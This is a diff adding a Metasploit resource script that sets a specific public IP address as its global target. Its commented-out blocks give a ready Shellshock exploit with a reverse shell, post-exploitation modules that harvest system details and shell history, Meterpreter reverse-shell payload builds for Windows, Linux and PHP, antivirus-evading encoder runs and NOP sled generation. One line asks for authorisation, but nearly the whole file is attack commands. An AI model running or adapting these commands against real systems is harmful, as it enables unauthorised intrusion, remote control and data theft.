@@ -1,0 +1,101 @@
+# Metasploit Module Type Examples
+# Demonstrates usage of exploit, post, payload, and encoder modules
+
+setg RHOSTS 104.26.0.181
+setg RHOST 104.26.0.181
+
+# ============================================
+# EXPLOIT MODULE EXAMPLE
+# ============================================
+# Note: Only run if vulnerability is confirmed and authorized
+
+# use exploit/multi/http/apache_mod_cgi_bash_env_exec
+# set RPORT 443
+# set SSL true
+# set TARGETURI /cgi-bin/test
+# set PAYLOAD generic/shell_reverse_tcp
+# set LHOST YOUR_IP_HERE
+# set LPORT 4444
+# exploit
+
+# ============================================
+# POST MODULE EXAMPLE
+# ============================================
+# Note: Requires active Meterpreter or shell session
+# First establish a session, then use post modules
+
+# use post/multi/gather/env
+# set SESSION 1
+# run
+
+# use post/linux/gather/enum_system
+# set SESSION 1
+# run
+
+# use post/multi/gather/shell_history
+# set SESSION 1
+# run
+
+# ============================================
+# PAYLOAD GENERATION EXAMPLE
+# ============================================
+
+# Windows Meterpreter Reverse TCP
+# use payload/windows/meterpreter/reverse_tcp
+# set LHOST YOUR_IP_HERE
+# set LPORT 4444
+# generate -f exe -o /tmp/windows_payload.exe
+
+# Linux Meterpreter Reverse TCP
+# use payload/linux/x64/meterpreter/reverse_tcp
+# set LHOST YOUR_IP_HERE
+# set LPORT 4444
+# generate -f elf -o /tmp/linux_payload.elf
+
+# PHP Meterpreter Reverse TCP
+# use payload/php/meterpreter/reverse_tcp
+# set LHOST YOUR_IP_HERE
+# set LPORT 4444
+# generate -f raw -o /tmp/php_payload.php
+
+# ============================================
+# ENCODER EXAMPLE
+# ============================================
+
+# Shikata Ga Nai Encoder (polymorphic XOR)
+# use encoder/x86/shikata_ga_nai
+# set PAYLOAD windows/meterpreter/reverse_tcp
+# set LHOST YOUR_IP_HERE
+# set LPORT 4444
+# generate -f exe -e shikata_ga_nai -i 5 -o /tmp/encoded_payload.exe
+
+# Alpha Upper Encoder
+# use encoder/x86/alpha_upper
+# set PAYLOAD windows/meterpreter/reverse_tcp
+# set LHOST YOUR_IP_HERE
+# set LPORT 4444
+# generate -f exe -e alpha_upper -o /tmp/alpha_encoded.exe
+
+# ============================================
+# NOP SLED EXAMPLE
+# ============================================
+
+# use nop/x86/simple
+# generate -s 100 -o /tmp/nop_sled.bin
+
+# use nop/x86/opty2
+# generate -s 100 -o /tmp/opty2_nop.bin
+
+
+
+
+
+
+
+
+
+
+
+
+
+
